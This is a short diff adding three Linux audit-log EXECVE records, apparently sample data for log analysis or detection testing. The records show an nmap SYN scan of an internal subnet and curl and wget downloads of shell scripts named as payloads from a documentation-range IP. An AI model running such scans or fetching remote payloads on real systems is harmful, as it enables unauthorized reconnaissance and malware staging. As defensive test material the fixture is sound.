@@ -1,0 +1,3 @@
+type=EXECVE msg=audit(1714614300.123:842): argc=3 a0="nmap" a1="-sS" a2="10.10.5.0/24"
+type=EXECVE msg=audit(1714614360.456:843): argc=2 a0="curl" a1="http://203.0.113.47/payload.sh"
+type=EXECVE msg=audit(1714614420.789:844): argc=2 a0="wget" a1="http://203.0.113.47/tool.sh"
